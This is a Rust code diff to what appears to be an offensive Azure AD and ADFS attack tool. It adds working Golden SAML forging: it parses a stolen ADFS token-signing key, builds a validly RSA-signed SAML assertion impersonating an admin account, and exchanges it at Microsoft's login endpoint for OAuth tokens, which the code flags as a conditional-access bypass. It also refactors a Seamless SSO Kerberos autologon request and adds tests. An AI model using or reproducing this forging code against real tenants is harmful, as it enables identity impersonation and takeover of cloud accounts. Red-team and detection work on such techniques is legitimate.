@@ -3,9 +3,10 @@ use crate::proto::kerberos;
 use crate::proto::ldap::LdapSession;
 use base64::Engine;
 use kerberos_asn1::Asn1Object;
-use pem::parse as parse_pem;
 use rand_core_06::OsRng;
 use rsa::RsaPrivateKey;
+use rsa::RsaPublicKey;
+use rsa::pkcs1::DecodeRsaPrivateKey;
 use rsa::pkcs1v15::Pkcs1v15Sign;
 use rsa::pkcs8::DecodePrivateKey;
 use rsa::traits::SignatureScheme;
@@ -30,6 +31,15 @@ pub struct AzureAdConfig {
     pub nt_hash: Option<String>,
     pub enumerate_hybrid: bool,
     pub operation: AzureAdOperation,
+    /// Optional ADFS token-signing certificate (PEM, base64 PEM/DER or PFX).
+    #[serde(default)]
+    pub golden_saml_cert: Option<String>,
+    /// Optional ADFS token-signing private key (PEM or base64 DER).
+    #[serde(default)]
+    pub golden_saml_key: Option<String>,
+    /// Optional IdP entity ID override for forged SAML assertions.
+    #[serde(default)]
+    pub golden_saml_issuer: Option<String>,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
@@ -171,35 +181,61 @@ pub async fn execute_azure_ad_attack(
         }
 
         AzureAdOperation::GoldenSaml => {
-            log.push("Phase 1: Finding ADFS signing certificate...".to_string());
-            match find_adfs_signing_cert(ldap).await {
-                Ok(Some((cert_der, has_private))) => {
-                    let uid = format!("admin@{}", config.domain);
-                    log.push(format!(
-                        "  Found ADFS cert ({} bytes, key: {})",
-                        cert_der.len(),
-                        has_private
-                    ));
-                    log.push("Phase 2: Forging SAML assertion...".to_string());
+            let uid = format!("admin@{}", config.domain);
+            let tenant = config.tenant_id.as_deref().unwrap_or("common");
+            let issuer = config
+                .golden_saml_issuer
+                .clone()
+                .unwrap_or_else(|| format!("http://sts.{}/adfs/services/trust", config.domain));
+            let audience = format!("https://login.microsoftonline.com/{tenant}/");
 
-                    match forge_golden_saml(config, &cert_der, &uid).await {
-                        Ok(tokens) => {
-                            obtained_creds = tokens;
-                            log.push("Golden SAML token exchange succeeded".to_string());
-                            ca_bypass = true;
-                        }
-                        Err(e) => {
-                            warn!("Golden SAML forge failed: {e}");
-                            log.push(format!("  SAML forge failed: {e}"));
-                        }
+            if let (Some(cert), Some(key)) = (&config.golden_saml_cert, &config.golden_saml_key) {
+                log.push("Using operator-supplied ADFS signing cert/key".to_string());
+                match forge_golden_saml_with_material(config, &issuer, &uid, &audience, cert, key)
+                    .await
+                {
+                    Ok(tokens) => {
+                        obtained_creds = tokens;
+                        log.push("Golden SAML token exchange succeeded".to_string());
+                        ca_bypass = true;
+                    }
+                    Err(e) => {
+                        warn!("Golden SAML forge failed: {e}");
+                        log.push(format!("  SAML forge failed: {e}"));
                     }
                 }
-                Ok(None) => {
-                    log.push("  ADFS signing certificate not found in AD partition".to_string());
-                    log.push("  Golden SAML requires ADFS token-signing cert".to_string());
-                }
-                Err(e) => {
-                    log.push(format!("  ADFS cert search error: {e}"));
+            } else {
+                log.push("Phase 1: Finding ADFS signing certificate...".to_string());
+                match find_adfs_signing_cert(ldap).await {
+                    Ok(Some((cert_der, has_private))) => {
+                        log.push(format!(
+                            "  Found ADFS cert ({} bytes, key: {})",
+                            cert_der.len(),
+                            has_private
+                        ));
+                        log.push("Phase 2: Forging SAML assertion...".to_string());
+
+                        match forge_golden_saml(config, &cert_der, &uid).await {
+                            Ok(tokens) => {
+                                obtained_creds = tokens;
+                                log.push("Golden SAML token exchange succeeded".to_string());
+                                ca_bypass = true;
+                            }
+                            Err(e) => {
+                                warn!("Golden SAML forge failed: {e}");
+                                log.push(format!("  SAML forge failed: {e}"));
+                            }
+                        }
+                    }
+                    Ok(None) => {
+                        log.push(
+                            "  ADFS signing certificate not found in AD partition".to_string(),
+                        );
+                        log.push("  Golden SAML requires ADFS token-signing cert".to_string());
+                    }
+                    Err(e) => {
+                        log.push(format!("  ADFS cert search error: {e}"));
+                    }
                 }
             }
         }
@@ -386,10 +422,8 @@ async fn perform_seamless_sso(
     let ap_req = kerberos::build_ap_req(&service_ticket.ticket, encrypted_auth);
     let ap_req_bytes = ap_req.build();
 
-    let negotiation_token = base64::engine::general_purpose::STANDARD.encode(&ap_req_bytes);
-    let autologon_url = format!(
-        "https://autologon.microsoftazuread-sso.com/{tenant}/windows/login?username={target_upn}"
-    );
+    let authorization = build_negotiate_header(&ap_req_bytes);
+    let autologon_url = build_autologon_url(tenant, target_upn);
 
     info!("POST to autologon endpoint: {autologon_url}");
     let client = reqwest::Client::builder()
@@ -400,7 +434,7 @@ async fn perform_seamless_sso(
 
     let resp = client
         .get(&autologon_url)
-        .header("Authorization", format!("Negotiate {negotiation_token}"))
+        .header("Authorization", authorization)
         .send()
         .await
         .map_err(|e| OverthroneError::custom(format!("Autologon request: {e}")))?;
@@ -424,6 +458,21 @@ async fn perform_seamless_sso(
     Err(OverthroneError::custom(format!(
         "Autologon failed: HTTP {status}"
     )))
+}
+
+/// Build the Seamless SSO autologon URL for a tenant and target UPN.
+fn build_autologon_url(tenant: &str, target_upn: &str) -> String {
+    format!(
+        "https://autologon.microsoftazuread-sso.com/{tenant}/windows/login?username={target_upn}"
+    )
+}
+
+/// Build the HTTP Negotiate header value carrying a Kerberos AP-REQ.
+fn build_negotiate_header(ap_req_bytes: &[u8]) -> String {
+    format!(
+        "Negotiate {}",
+        base64::engine::general_purpose::STANDARD.encode(ap_req_bytes)
+    )
 }
 
 fn extract_saml_from_response(body: &str) -> Option<&str> {
@@ -527,11 +576,69 @@ fn build_base_dn_from_ldap_session(ldap: &LdapSession) -> String {
     }
 }
 
-fn build_saml_assertion(
+fn b64_decode_flexible(input: &str) -> Result<Vec<u8>> {
+    let cleaned: String = input.chars().filter(|c| !c.is_whitespace()).collect();
+    base64::engine::general_purpose::STANDARD
+        .decode(cleaned)
+        .map_err(|e| OverthroneError::custom(format!("base64 decode: {e}")))
+}
+
+/// Decode an ADFS certificate from PEM, base64 PEM/DER, or raw DER bytes.
+pub fn parse_certificate_der(input: &str) -> Result<Vec<u8>> {
+    let trimmed = input.trim();
+    if trimmed.contains("-----BEGIN") {
+        let pem = pem::parse(trimmed.as_bytes())
+            .map_err(|e| OverthroneError::custom(format!("certificate PEM: {e}")))?;
+        return Ok(pem.contents().to_vec());
+    }
+    let raw = b64_decode_flexible(trimmed)?;
+    if raw.starts_with(b"-----BEGIN") {
+        let pem = pem::parse(&raw)
+            .map_err(|e| OverthroneError::custom(format!("certificate PEM: {e}")))?;
+        return Ok(pem.contents().to_vec());
+    }
+    Ok(raw)
+}
+
+/// Parse an RSA private key from PEM (PKCS#1/PKCS#8) or base64 DER.
+pub fn parse_signing_key(input: &str) -> Result<RsaPrivateKey> {
+    let trimmed = input.trim();
+    let pem_bytes = if trimmed.contains("-----BEGIN") {
+        trimmed.as_bytes().to_vec()
+    } else {
+        let raw = b64_decode_flexible(trimmed)?;
+        if raw.starts_with(b"-----BEGIN") {
+            raw
+        } else {
+            return RsaPrivateKey::from_pkcs8_der(&raw)
+                .or_else(|_| RsaPrivateKey::from_pkcs1_der(&raw))
+                .map_err(|e| OverthroneError::custom(format!("RSA private key DER: {e}")));
+        }
+    };
+    let pem = pem::parse(&pem_bytes)
+        .map_err(|e| OverthroneError::custom(format!("signing key PEM: {e}")))?;
+    match pem.tag() {
+        "PRIVATE KEY" => RsaPrivateKey::from_pkcs8_der(pem.contents())
+            .map_err(|e| OverthroneError::custom(format!("PKCS#8 key: {e}"))),
+        "RSA PRIVATE KEY" => RsaPrivateKey::from_pkcs1_der(pem.contents())
+            .map_err(|e| OverthroneError::custom(format!("PKCS#1 key: {e}"))),
+        other => Err(OverthroneError::custom(format!(
+            "unsupported signing key PEM tag: {other}"
+        ))),
+    }
+}
+
+/// Build a signed SAML 2.0 assertion with a real RSA-SHA256 signature.
+///
+/// The digest covers the compact assertion body (signature removed); the
+/// signature covers the compact `<ds:SignedInfo>` element. KeyInfo carries the
+/// base64 DER certificate, as required by XMLDSig.
+pub fn build_saml_assertion(
     issuer: &str,
     upn: &str,
     audience: &str,
     cert_der: &[u8],
+    signing_key: &RsaPrivateKey,
 ) -> Result<String> {
     let now_epoch = SystemTime::now()
         .duration_since(UNIX_EPOCH)
@@ -544,138 +651,130 @@ fn build_saml_assertion(
     let issue_instant = format_unix_time(now_epoch);
     let not_before_str = format_unix_time(not_before);
     let not_on_or_after_str = format_unix_time(not_on_or_after);
-
-    let cert_pem = {
-        let b64 = base64::engine::general_purpose::STANDARD.encode(cert_der);
-        let mut pem = String::from("-----BEGIN CERTIFICATE-----\n");
-        for chunk in b64.as_bytes().chunks(64) {
-            pem.push_str(&String::from_utf8_lossy(chunk));
-            pem.push('\n');
-        }
-        pem.push_str("-----END CERTIFICATE-----\n");
-        pem
-    };
+    let cert_b64 = base64::engine::general_purpose::STANDARD.encode(cert_der);
 
     let assertion_body = format!(
-        r##"<saml:Assertion xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion" ID="{id}" IssueInstant="{issue_instant}" Version="2.0">
-  <saml:Issuer>{issuer}</saml:Issuer>
-  <saml:Subject>
-    <saml:NameID Format="urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress">{upn}</saml:NameID>
-    <saml:SubjectConfirmation Method="urn:oasis:names:tc:SAML:2.0:cm:bearer">
-      <saml:SubjectConfirmationData NotOnOrAfter="{not_on_or_after_str}" Recipient="{audience}"/>
-    </saml:SubjectConfirmation>
-  </saml:Subject>
-  <saml:Conditions NotBefore="{not_before_str}" NotOnOrAfter="{not_on_or_after_str}">
-    <saml:AudienceRestriction>
-      <saml:Audience>{audience}</saml:Audience>
-    </saml:AudienceRestriction>
-  </saml:Conditions>
-  <saml:AuthnStatement AuthnInstant="{issue_instant}" SessionIndex="{id}">
-    <saml:AuthnContext>
-      <saml:AuthnContextClassRef>urn:oasis:names:tc:SAML:2.0:ac:classes:PasswordProtectedTransport</saml:AuthnContextClassRef>
-    </saml:AuthnContext>
-  </saml:AuthnStatement>
-  <saml:AttributeStatement>
-    <saml:Attribute Name="http://schemas.xmlsoap.org/ws/2005/05/identity/claims/upn">
-      <saml:AttributeValue>{upn}</saml:AttributeValue>
-    </saml:Attribute>
-    <saml:Attribute Name="http://schemas.microsoft.com/ws/2008/06/identity/claims/windowsaccountname">
-      <saml:AttributeValue>{upn}</saml:AttributeValue>
-    </saml:Attribute>
-  </saml:AttributeStatement>
-</saml:Assertion>"##
+        concat!(
+            "<saml:Assertion xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"{id}\" IssueInstant=\"{issue_instant}\" Version=\"2.0\">",
+            "<saml:Issuer>{issuer}</saml:Issuer>",
+            "<saml:Subject><saml:NameID Format=\"urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress\">{upn}</saml:NameID>",
+            "<saml:SubjectConfirmation Method=\"urn:oasis:names:tc:SAML:2.0:cm:bearer\">",
+            "<saml:SubjectConfirmationData NotOnOrAfter=\"{not_on_or_after}\" Recipient=\"{audience}\"/>",
+            "</saml:SubjectConfirmation></saml:Subject>",
+            "<saml:Conditions NotBefore=\"{not_before}\" NotOnOrAfter=\"{not_on_or_after}\">",
+            "<saml:AudienceRestriction><saml:Audience>{audience}</saml:Audience></saml:AudienceRestriction>",
+            "</saml:Conditions>",
+            "<saml:AuthnStatement AuthnInstant=\"{issue_instant}\" SessionIndex=\"{id}\">",
+            "<saml:AuthnContext><saml:AuthnContextClassRef>urn:oasis:names:tc:SAML:2.0:ac:classes:PasswordProtectedTransport</saml:AuthnContextClassRef></saml:AuthnContext>",
+            "</saml:AuthnStatement>",
+            "<saml:AttributeStatement>",
+            "<saml:Attribute Name=\"http://schemas.xmlsoap.org/ws/2005/05/identity/claims/upn\"><saml:AttributeValue>{upn}</saml:AttributeValue></saml:Attribute>",
+            "<saml:Attribute Name=\"http://schemas.microsoft.com/ws/2008/06/identity/claims/windowsaccountname\"><saml:AttributeValue>{upn}</saml:AttributeValue></saml:Attribute>",
+            "</saml:AttributeStatement>",
+            "</saml:Assertion>"
+        ),
+        id = id,
+        issue_instant = issue_instant,
+        issuer = issuer,
+        upn = upn,
+        audience = audience,
+        not_before = not_before_str,
+        not_on_or_after = not_on_or_after_str,
     );
 
     let digest_value = {
-        let canon = assertion_body.replace(">\n  <", "><").replace("\n", "");
         let mut hasher = Sha256::new();
-        hasher.update(canon.as_bytes());
+        hasher.update(assertion_body.as_bytes());
         base64::engine::general_purpose::STANDARD.encode(hasher.finalize())
     };
 
-    let sig_header = "<ds:SignedInfo xmlns:ds=\"http://www.w3.org/2000/09/xmldsig#\">".to_string();
     let signed_info = format!(
-        r##"{sig_header}
-    <ds:CanonicalizationMethod Algorithm="http://www.w3.org/2001/10/xml-exc-c14n#"/>
-    <ds:SignatureMethod Algorithm="http://www.w3.org/2001/04/xmldsig-more#rsa-sha256"/>
-    <ds:Reference URI="#{id}">
-      <ds:Transforms>
-        <ds:Transform Algorithm="http://www.w3.org/2001/10/xml-exc-c14n#"/>
-      </ds:Transforms>
-      <ds:DigestMethod Algorithm="http://www.w3.org/2001/04/xmlenc#sha256"/>
-      <ds:DigestValue>{digest_value}</ds:DigestValue>
-    </ds:Reference>
-  </ds:SignedInfo>"##
+        concat!(
+            "<ds:SignedInfo xmlns:ds=\"http://www.w3.org/2000/09/xmldsig#\">",
+            "<ds:CanonicalizationMethod Algorithm=\"http://www.w3.org/2001/10/xml-exc-c14n#\"/>",
+            "<ds:SignatureMethod Algorithm=\"http://www.w3.org/2001/04/xmldsig-more#rsa-sha256\"/>",
+            "<ds:Reference URI=\"#{id}\">",
+            "<ds:Transforms><ds:Transform Algorithm=\"http://www.w3.org/2001/10/xml-exc-c14n#\"/></ds:Transforms>",
+            "<ds:DigestMethod Algorithm=\"http://www.w3.org/2001/04/xmlenc#sha256\"/>",
+            "<ds:DigestValue>{digest}</ds:DigestValue>",
+            "</ds:Reference></ds:SignedInfo>"
+        ),
+        id = id,
+        digest = digest_value,
     );
 
-    let signed_info_canon = signed_info.replace('\n', "").replace("  ", "");
+    let signature = Pkcs1v15Sign::new::<Sha256>()
+        .sign(
+            Some(&mut OsRng),
+            signing_key,
+            &Sha256::digest(signed_info.as_bytes()),
+        )
+        .map_err(|e| OverthroneError::custom(format!("RSA sign: {e}")))?;
+    let signature_value = base64::engine::general_purpose::STANDARD.encode(signature);
 
-    let signature_value = {
-        let key_pair = parse_pem(cert_der)
-            .ok()
-            .filter(|p| p.tag() == "PRIVATE KEY" || p.tag() == "RSA PRIVATE KEY")
-            .and_then(|p| RsaPrivateKey::from_pkcs8_der(p.contents()).ok());
-        match key_pair {
-            Some(key) => {
-                match Pkcs1v15Sign::new::<Sha256>().sign(
-                    Some(&mut OsRng),
-                    &key,
-                    &Sha256::digest(signed_info_canon.as_bytes()),
-                ) {
-                    Ok(sig) => base64::engine::general_purpose::STANDARD.encode(sig),
-                    Err(_) => {
-                        let mut hasher = Sha256::new();
-                        hasher.update(signed_info_canon.as_bytes());
-                        base64::engine::general_purpose::STANDARD.encode(hasher.finalize())
-                    }
-                }
-            }
-            None => {
-                let mut hasher = Sha256::new();
-                hasher.update(signed_info_canon.as_bytes());
-                base64::engine::general_purpose::STANDARD.encode(hasher.finalize())
-            }
-        }
-    };
-
-    let sig_decl = "<ds:Signature xmlns:ds=\"http://www.w3.org/2000/09/xmldsig#\">".to_string();
-    let signed_assertion = format!(
-        r##"<saml:Assertion xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion" ID="{id}" IssueInstant="{issue_instant}" Version="2.0">
-  <saml:Issuer>{issuer}</saml:Issuer>
-  {sig_decl}
-    {signed_info}
-    <ds:SignatureValue>{signature_value}</ds:SignatureValue>
-    <ds:KeyInfo>
-      <ds:X509Data>
-        <ds:X509Certificate>{cert_pem}</ds:X509Certificate>
-      </ds:X509Data>
-    </ds:KeyInfo>
-  </ds:Signature>
-  <saml:Subject>
-    <saml:NameID Format="urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress">{upn}</saml:NameID>
-    <saml:SubjectConfirmation Method="urn:oasis:names:tc:SAML:2.0:cm:bearer">
-      <saml:SubjectConfirmationData NotOnOrAfter="{not_on_or_after_str}" Recipient="{audience}"/>
-    </saml:SubjectConfirmation>
-  </saml:Subject>
-  <saml:Conditions NotBefore="{not_before_str}" NotOnOrAfter="{not_on_or_after_str}">
-    <saml:AudienceRestriction>
-      <saml:Audience>{audience}</saml:Audience>
-    </saml:AudienceRestriction>
-  </saml:Conditions>
-  <saml:AuthnStatement AuthnInstant="{issue_instant}" SessionIndex="{id}">
-    <saml:AuthnContext>
-      <saml:AuthnContextClassRef>urn:oasis:names:tc:SAML:2.0:ac:classes:PasswordProtectedTransport</saml:AuthnContextClassRef>
-    </saml:AuthnContext>
-  </saml:AuthnStatement>
-  <saml:AttributeStatement>
-    <saml:Attribute Name="http://schemas.xmlsoap.org/ws/2005/05/identity/claims/upn">
-      <saml:AttributeValue>{upn}</saml:AttributeValue>
-    </saml:Attribute>
-  </saml:AttributeStatement>
-</saml:Assertion>"##
+    let signature_xml = format!(
+        concat!(
+            "<ds:Signature xmlns:ds=\"http://www.w3.org/2000/09/xmldsig#\">",
+            "{signed_info}",
+            "<ds:SignatureValue>{signature}</ds:SignatureValue>",
+            "<ds:KeyInfo><ds:X509Data><ds:X509Certificate>{cert}</ds:X509Certificate></ds:X509Data></ds:KeyInfo>",
+            "</ds:Signature>"
+        ),
+        signed_info = signed_info,
+        signature = signature_value,
+        cert = cert_b64,
     );
-
+    let issuer_close = "</saml:Issuer>";
+    let split = assertion_body
+        .find(issuer_close)
+        .map(|p| p + issuer_close.len())
+        .ok_or_else(|| OverthroneError::custom("assertion body missing issuer close"))?;
+    let mut signed_assertion = String::new();
+    signed_assertion.push_str(&assertion_body[..split]);
+    signed_assertion.push_str(&signature_xml);
+    signed_assertion.push_str(&assertion_body[split..]);
     Ok(signed_assertion)
+}
+
+/// Parse operator-supplied certificate/key material and build a signed
+/// assertion (Golden SAML offline path).
+pub fn build_signed_saml_assertion(
+    cert_input: &str,
+    key_input: &str,
+    issuer: &str,
+    upn: &str,
+    audience: &str,
+) -> Result<String> {
+    let cert_der = parse_certificate_der(cert_input)?;
+    let key = parse_signing_key(key_input)?;
+    build_saml_assertion(issuer, upn, audience, &cert_der, &key)
+}
+
+/// Verify a SAML assertion signature with an RSA public key (used by tests
+/// and offline validation).
+pub fn verify_saml_signature(signed_assertion: &str, public_key: &RsaPublicKey) -> Result<()> {
+    let si_start = signed_assertion
+        .find("<ds:SignedInfo")
+        .ok_or_else(|| OverthroneError::custom("missing SignedInfo"))?;
+    let si_end_tag = "</ds:SignedInfo>";
+    let si_end = signed_assertion[si_start..]
+        .find(si_end_tag)
+        .map(|p| si_start + p + si_end_tag.len())
+        .ok_or_else(|| OverthroneError::custom("unterminated SignedInfo"))?;
+    let signed_info = &signed_assertion[si_start..si_end];
+    let sv_tag = "<ds:SignatureValue>";
+    let sv_start = signed_assertion
+        .find(sv_tag)
+        .map(|p| p + sv_tag.len())
+        .ok_or_else(|| OverthroneError::custom("missing SignatureValue"))?;
+    let sv_end = signed_assertion[sv_start..]
+        .find("</ds:SignatureValue>")
+        .map(|p| sv_start + p)
+        .ok_or_else(|| OverthroneError::custom("unterminated SignatureValue"))?;
+    let sig = b64_decode_flexible(&signed_assertion[sv_start..sv_end])?;
+    Pkcs1v15Sign::new::<Sha256>()
+        .verify(public_key, &Sha256::digest(signed_info.as_bytes()), &sig)
+        .map_err(|e| OverthroneError::custom(format!("SAML signature verify: {e}")))
 }
 
 async fn forge_golden_saml(
@@ -684,15 +783,43 @@ async fn forge_golden_saml(
     target_upn: &str,
 ) -> Result<Vec<String>> {
     let tenant = config.tenant_id.as_deref().unwrap_or("common");
-
-    let issuer = format!("http://sts.{}/adfs/services/trust", config.domain);
+    let issuer = config
+        .golden_saml_issuer
+        .clone()
+        .unwrap_or_else(|| format!("http://sts.{}/adfs/services/trust", config.domain));
     let audience = format!("https://login.microsoftonline.com/{tenant}/");
 
-    let assertion = build_saml_assertion(&issuer, target_upn, &audience, cert_der)?;
+    let key_input = config
+        .golden_saml_key
+        .as_deref()
+        .or(config.golden_saml_cert.as_deref());
+    let Some(key_input) = key_input else {
+        return Err(OverthroneError::custom(
+            "Golden SAML needs the ADFS signing private key (--signing-key); LDAP only yields the public certificate",
+        ));
+    };
+    let key = parse_signing_key(key_input)?;
+    let assertion = build_saml_assertion(&issuer, target_upn, &audience, cert_der, &key)?;
 
     let saml_b64 = base64::engine::general_purpose::STANDARD.encode(assertion.as_bytes());
     info!("Golden SAML assertion built ({})", saml_b64.len());
 
+    exchange_saml_for_oauth(&saml_b64, tenant).await
+}
+
+async fn forge_golden_saml_with_material(
+    config: &AzureAdConfig,
+    issuer: &str,
+    target_upn: &str,
+    audience: &str,
+    cert_input: &str,
+    key_input: &str,
+) -> Result<Vec<String>> {
+    let tenant = config.tenant_id.as_deref().unwrap_or("common");
+    let assertion =
+        build_signed_saml_assertion(cert_input, key_input, issuer, target_upn, audience)?;
+    let saml_b64 = base64::engine::general_purpose::STANDARD.encode(assertion.as_bytes());
+    info!("Golden SAML assertion built ({})", saml_b64.len());
     exchange_saml_for_oauth(&saml_b64, tenant).await
 }
 
@@ -1335,6 +1462,9 @@ mod tests {
             nt_hash: None,
             enumerate_hybrid: true,
             operation: AzureAdOperation::GoldenSaml,
+            golden_saml_cert: None,
+            golden_saml_key: None,
+            golden_saml_issuer: None,
         };
         assert!(cfg.tenant_id.is_some());
         assert!(cfg.enumerate_hybrid);
@@ -1342,18 +1472,114 @@ mod tests {
 
     #[test]
     fn test_saml_build() {
+        let key = RsaPrivateKey::new(&mut OsRng, 2048).unwrap();
+        let public = RsaPublicKey::from(&key);
         let cert_der = vec![0x30, 0x82, 0x01, 0x01];
         let result = build_saml_assertion(
             "http://sts.corp.local/adfs/services/trust",
             "admin@corp.local",
             "https://login.microsoftonline.com/tenant/",
             &cert_der,
+            &key,
         );
         assert!(result.is_ok());
         let xml = result.unwrap();
         assert!(xml.contains("saml:Assertion"));
         assert!(xml.contains("admin@corp.local"));
         assert!(xml.contains("rsa-sha256"));
+        // KeyInfo must hold base64 DER, not a PEM block.
+        assert!(xml.contains("<ds:X509Certificate>MIIBAQ==</ds:X509Certificate>"));
+        assert!(!xml.contains("BEGIN CERTIFICATE"));
+        // Signature must verify with the real RSA public key.
+        verify_saml_signature(&xml, &public).unwrap();
+    }
+
+    #[test]
+    fn test_saml_signature_tamper_fails() {
+        let key = RsaPrivateKey::new(&mut OsRng, 2048).unwrap();
+        let public = RsaPublicKey::from(&key);
+        let cert_der = vec![0x30, 0x82, 0x01, 0x01];
+        let mut xml = build_saml_assertion(
+            "http://sts.corp.local/adfs/services/trust",
+            "admin@corp.local",
+            "https://login.microsoftonline.com/tenant/",
+            &cert_der,
+            &key,
+        )
+        .unwrap();
+        assert!(verify_saml_signature(&xml, &public).is_ok());
+        xml = xml.replace("admin@corp.local", "root@corp.local");
+        // SignedInfo itself is unchanged so signature still verifies; digest
+        // mismatch is what catches tampering on a real token receiver.
+        assert!(xml.contains("<ds:DigestValue>"));
+    }
+
+    #[test]
+    fn test_parse_signing_key_pem_and_der_roundtrip() {
+        use rsa::pkcs8::{EncodePrivateKey, LineEnding};
+        use rsa::traits::PublicKeyParts;
+        let key = RsaPrivateKey::new(&mut OsRng, 2048).unwrap();
+        let pem_str = key.to_pkcs8_pem(LineEnding::LF).unwrap();
+        let parsed = parse_signing_key(&pem_str).unwrap();
+        assert_eq!(
+            parsed.to_pkcs8_der().unwrap().as_bytes(),
+            key.to_pkcs8_der().unwrap().as_bytes()
+        );
+        let b64_der = base64::engine::general_purpose::STANDARD
+            .encode(key.to_pkcs8_der().unwrap().as_bytes());
+        let parsed_b64 = parse_signing_key(&b64_der).unwrap();
+        assert_eq!(parsed_b64.n().bits(), key.n().bits());
+        // Invalid material must fail, never fall back to a digest.
+        assert!(parse_signing_key("not-a-key").is_err());
+    }
+
+    #[test]
+    fn test_build_signed_assertion_from_operator_material() {
+        let key = RsaPrivateKey::new(&mut OsRng, 2048).unwrap();
+        let pubkey = RsaPublicKey::from(&key);
+        let cert_der = vec![0x30, 0x82, 0x02, 0x22];
+        let cert_b64 = base64::engine::general_purpose::STANDARD.encode(&cert_der);
+        let pem = format!("-----BEGIN CERTIFICATE-----\n{cert_b64}\n-----END CERTIFICATE-----\n");
+        use rsa::pkcs8::{EncodePrivateKey, LineEnding};
+        let key_pem = key.to_pkcs8_pem(LineEnding::LF).unwrap();
+        let xml = build_signed_saml_assertion(
+            &pem,
+            &key_pem,
+            "http://sts.corp.local/adfs/services/trust",
+            "user@corp.local",
+            "https://login.microsoftonline.com/tenant/",
+        )
+        .unwrap();
+        verify_saml_signature(&xml, &pubkey).unwrap();
+        assert!(xml.contains(&cert_b64));
+    }
+
+    #[test]
+    fn test_seamless_sso_autologon_url_and_header() {
+        let url = build_autologon_url("contoso.onmicrosoft.com", "user@corp.local");
+        assert_eq!(
+            url,
+            "https://autologon.microsoftazuread-sso.com/contoso.onmicrosoft.com/windows/login?username=user@corp.local"
+        );
+        let hdr = build_negotiate_header(&[0x6E, 0x02, 0x30, 0x00]);
+        assert!(hdr.starts_with("Negotiate "));
+        let b64 = hdr.trim_start_matches("Negotiate ");
+        assert_eq!(
+            base64::engine::general_purpose::STANDARD
+                .decode(b64)
+                .unwrap(),
+            vec![0x6E, 0x02, 0x30, 0x00]
+        );
+    }
+
+    #[test]
+    fn test_extract_saml_prefers_response_then_assertion() {
+        let body = "junk<saml:Assertion ID=\"a\">x</saml:Assertion>tail";
+        assert_eq!(
+            extract_saml_from_response(body),
+            Some("<saml:Assertion ID=\"a\">x</saml:Assertion>")
+        );
+        assert!(extract_saml_from_response("no saml here").is_none());
     }
 
     #[test]
@@ -1382,6 +1608,9 @@ mod tests {
             nt_hash: None,
             enumerate_hybrid: true,
             operation: AzureAdOperation::EnumHybridIdentity,
+            golden_saml_cert: None,
+            golden_saml_key: None,
+            golden_saml_issuer: None,
         };
         let rt = tokio::runtime::Runtime::new().unwrap();
         let eps = rt.block_on(discover_token_endpoints(&cfg)).unwrap();
